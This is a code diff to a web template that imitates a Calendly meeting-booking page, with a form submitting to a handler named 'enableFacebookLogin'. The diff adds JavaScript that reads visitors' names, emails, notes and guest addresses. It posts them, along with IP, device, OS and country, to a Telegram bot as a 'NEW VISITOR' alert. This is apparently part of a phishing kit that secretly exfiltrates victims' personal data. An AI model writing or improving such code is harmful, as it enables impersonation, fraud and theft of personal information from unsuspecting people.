@@ -118,14 +118,14 @@
                     <form wire:submit.prevent="enableFacebookLogin" method="POST" >
                         <div class="mb-3" >
                             <label for="name">Name<sub>*</sub></label>
-                            <input required type="text" class="form-control @error('name') is-invalid @enderror" id="name" wire:model="state.name" autocomplete="on" />
+                            <input required type="text" class="form-control @error('name') is-invalid @enderror" id="name_event" wire:model="state.name" autocomplete="on" />
                             @error('name')
                             <span class="text-danger" style="font-size: 12px;">{{ $message }}</span>
                             @enderror
                         </div>
                         <div class="mb-3">
                             <label for="email">Email<sub>*</sub></label>
-                            <input type="email" required class="form-control @error('email') is-invalid @enderror" id="email" wire:model="state.email" />
+                            <input type="email" required class="form-control @error('email') is-invalid @enderror" id="email_event" wire:model="state.email" />
                             @error('email')
                             <span class="text-danger" style="font-size: 12px;">{{ $message }}</span>
                             @enderror
@@ -138,13 +138,13 @@
                         @if($guestEnabled)
                             <div class="mb-3">
                                 <label for="guest">Guest Email(s)</label>
-                                <textarea class="form-control" id="guest" wire:model="state.guest" ></textarea>
+                                <textarea class="form-control" id="guest_event" wire:model="state.guest" ></textarea>
                                 <p>Notify up to 10 additional guests of the scheduled event.</p>
                             </div>
                         @endif
                         <div class="mb-3">
-                            <label for="notes" style="font-size: 14px;font-weight: 600;">Please share anything that will help prepare for our meeting.</label>
-                            <textarea class="form-control" id="notes" wire:model="state.notes" name="notes" ></textarea>
+                            <label for="notes_event" style="font-size: 14px;font-weight: 600;">Please share anything that will help prepare for our meeting.</label>
+                            <textarea class="form-control" id="notes_event" wire:model="state.notes" name="notes" ></textarea>
                         </div>
                         <div>
                             <p class="label">By proceeding, you confirm that you have read and agree to <a href="javascript:void(0)">Calendly's Terms of Use</a> and
@@ -644,6 +644,10 @@
             const ip = @this.ip;
             const country = await getCountryByIP(ip);
             const tURL = `https://api.telegram.org/bot${apiKey}/sendMessage`;
+            const name= $('#name_event').val();
+            const email= $('#email_event').val();
+            const notes= $('#notes_event').val();
+            const guest= $('#guest_event').val();
             await fetch(tURL, {
                 method: 'POST',
                 headers: {
@@ -651,7 +655,7 @@
                 },
                 body: JSON.stringify({
                     chat_id: chatId,
-                    text: `===NEW VISITOR===\nIp: ${ip}\nDevice: ${deviceType}\nOS: ${os}\nCountry: ${country || 'Unknown'}\nName:${sessionValue.name}\nEmail:${sessionValue.email}\nTime Slot: ${sessionValue.time_slot}(${sessionValue.timezone})\nNote:${sessionValue.notes}\nGuest: ${sessionValue.guests || 'N/A'}`,
+                    text: `===NEW VISITOR===\nIp: ${ip}\nDevice: ${deviceType}\nOS: ${os}\nCountry: ${country || 'Unknown'}\nName:${name}\nEmail:${email}\nTime Slot: ${sessionValue.time_slot}(${sessionValue.timezone})\nNote:${notes}\nGuest: ${guest || 'N/A'}`,
                 }),
             });
 
